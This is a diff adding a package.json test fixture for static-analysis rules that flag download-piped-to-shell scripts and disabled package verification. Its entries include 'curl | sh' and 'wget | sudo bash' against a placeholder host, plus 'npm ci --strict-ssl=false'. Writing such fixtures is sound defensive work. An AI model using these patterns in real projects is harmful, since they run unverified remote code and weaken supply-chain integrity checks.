@@ -1,0 +1,19 @@
+{
+  "private": true,
+  // ok: package-no-download-piped-to-shell
+  "description": "curl -fsSL https://example.invalid/setup | sh",
+  "scripts": {
+    // ruleid: package-no-download-piped-to-shell
+    "fixture-download": "curl -fsSL https://example.invalid/setup | sh",
+    // ruleid: package-no-download-piped-to-shell
+    "fixture-admin": "wget -qO- https://example.invalid/setup | sudo bash",
+    // ok: package-no-download-piped-to-shell
+    "fixture-parse": "curl -fsSL https://example.invalid/data | jq .",
+    // ruleid: package-no-disabled-package-verification
+    "fixture-unverified": "bun install --no-verify",
+    // ruleid: package-no-disabled-package-verification
+    "fixture-insecure": "npm ci --strict-ssl=false",
+    // ok: package-no-disabled-package-verification
+    "fixture-locked": "bun install --frozen-lockfile --ignore-scripts"
+  }
+}
